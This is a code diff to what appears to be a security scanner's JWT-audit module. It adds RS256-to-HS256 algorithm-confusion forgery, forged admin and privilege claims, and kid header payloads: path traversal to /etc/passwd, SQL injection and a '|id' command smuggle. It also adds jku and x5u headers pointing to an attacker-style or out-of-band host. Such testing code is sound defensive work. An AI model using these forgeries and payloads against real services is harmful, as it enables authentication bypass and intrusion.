@@ -142,7 +142,57 @@ def _same_json(a, b):
         return False
 
 
-def run(targets: List[str], auth_token: str = None, jwt_audit: str = None):
+
+
+def _jwk_to_pem(jwk):
+    """Convert an RSA JWK to a PEM public key; returns None if unsupported."""
+    try:
+        from cryptography.hazmat.primitives import serialization
+        from cryptography.hazmat.primitives.asymmetric import rsa
+    except Exception:  # noqa: BLE001
+        return None
+    if str(jwk.get("kty", "")).upper() != "RSA":
+        return None
+    try:
+        n = int.from_bytes(_b64d(jwk["n"]), "big")
+        e = int.from_bytes(_b64d(jwk["e"]), "big")
+        public = rsa.RSAPublicNumbers(e, n).public_key()
+        return public.public_bytes(
+            serialization.Encoding.PEM,
+            serialization.PublicFormat.SubjectPublicKeyInfo)
+    except Exception:  # noqa: BLE001
+        return None
+
+
+def _confusion_secrets(cfg, base):
+    """Return candidate RSA public keys as HMAC secrets for alg confusion."""
+    secrets = []
+    public_key = cfg.get("public_key")
+    if public_key:
+        try:
+            if str(public_key).lstrip().startswith("-----BEGIN"):
+                secrets.append(str(public_key).encode())
+            else:
+                secrets.append(open(public_key, "rb").read())
+        except OSError:
+            pass
+    jwks_url = cfg.get("jwks_url")
+    if jwks_url:
+        try:
+            url = (jwks_url if str(jwks_url).startswith(("http://", "https://"))
+                   else urljoin(base, str(jwks_url)))
+            response = requests.get(url, timeout=15, verify=False)
+            for jwk in (response.json().get("keys") or []):
+                pem = _jwk_to_pem(jwk)
+                if pem:
+                    secrets.append(pem)
+        except Exception:  # noqa: BLE001
+            pass
+    return secrets
+
+
+def run(targets: List[str], auth_token: str = None, jwt_audit: str = None,
+        oob_domain: str = None, oob=None):
     if not jwt_audit:
         print("[SKIP] jwt_audit: no --jwt-audit config", flush=True)
         return []
@@ -174,17 +224,34 @@ def run(targets: List[str], auth_token: str = None, jwt_audit: str = None):
     mutations["expired"] = _forge(header, {**payload, "exp": int(time.time()) - 3600}, sig)
     mutations["exp removed"] = _forge(header, {k: v for k, v in payload.items()
                                                if k != "exp"}, sig)
-    for claim, value in (("is_admin", True), ("admin", True), ("role", "admin"),
-                         ("role", "superadmin"), ("user_id", 1),
-                         ("tenant_id", "admin"), ("sub", "admin")):
-        mutations[f"claim {claim}"] = _forge(header, {**payload, claim: value}, sig)
+    for claim, value in (
+            ("is_admin", True), ("admin", True), ("role", "admin"),
+            ("role", "superadmin"), ("user_id", 1),
+            ("tenant_id", "admin"), ("sub", "admin"),
+            ("scope", "admin"), ("scope", "openid admin"),
+            ("permissions", ["admin"]), ("permissions", "*"),
+            ("is_staff", True), ("email_verified", True),
+            ("verified", True), ("kycStatus", "APPROVED"),
+            ("org_id", "admin"), ("plan", "enterprise"),
+            ("account_type", "admin"), ("iss", "https://attacker.invalid"),
+            ("aud", "admin"), ("iat", int(time.time()) + 86400),
+            ("nbf", int(time.time()) + 86400),
+            ("exp", int(time.time()) + 86400 * 3650)):
+        mutations[f"claim {claim}={value}"] = _forge(
+            header, {**payload, claim: value}, sig)
     for kid in ("../../../../etc/passwd", "..%2f..%2fetc%2fpasswd",
-                "' OR 1=1--", "null", "\x00"):
+                "../../../../dev/null", "/dev/null", "file:///etc/passwd",
+                "' OR 1=1--", "|id", "null", "\x00", "key1"):
         mutations[f"kid {kid}"] = _forge({**header, "kid": kid}, payload, sig)
-    mutations["jku injection"] = _forge(
-        {**header, "jku": "https://attacker.invalid/jwks.json"}, payload, sig)
-    mutations["x5u injection"] = _forge(
-        {**header, "x5u": "https://attacker.invalid/cert.pem"}, payload, sig)
+    jku = "https://attacker.invalid/jwks.json"
+    x5u = "https://attacker.invalid/cert.pem"
+    if oob_domain:
+        jku = f"https://{oob_domain}/jwks.json"
+        x5u = f"https://{oob_domain}/cert.pem"
+    mutations["jku injection"] = _forge({**header, "jku": jku}, payload, sig)
+    mutations["x5u injection"] = _forge({**header, "x5u": x5u}, payload, sig)
+    mutations["crit injection"] = _forge(
+        {**header, "crit": ["exp"], "exp": "x"}, payload, sig)
 
     for base in targets:
         ok, why = probe_reachable(requests.Session(), base)
@@ -215,6 +282,20 @@ def run(targets: List[str], auth_token: str = None, jwt_audit: str = None):
             print(f"[skip] jwt_audit: baseline token not accepted "
                   f"({getattr(baseline, 'status_code', None)})", flush=True)
             continue
+
+        # RS256 -> HS256 confusion: use the public key bytes as the HMAC key.
+        for pem in _confusion_secrets(cfg, base):
+            confused_header = {"alg": "HS256", "typ": "JWT"}
+            message = _forge(confused_header, payload, "").rsplit(".", 1)[0]
+            confused = f"{message}.{_sign('HS256', message, pem.decode())}"
+            cr = _call(url, method, confused)
+            if _ok(cr) and _same_json(baseline, cr):
+                f = finding("CRITICAL",
+                            "JWT algorithm confusion (RS256 -> HS256)", url,
+                            "HMAC token signed with the RSA public key was accepted",
+                            cr.text[:300])
+                annotate(f, method, url, confused, "alg-confusion", cr)
+                break
 
         anon = _call(url, method, None)
         if _ok(anon) and _same_json(baseline, anon):
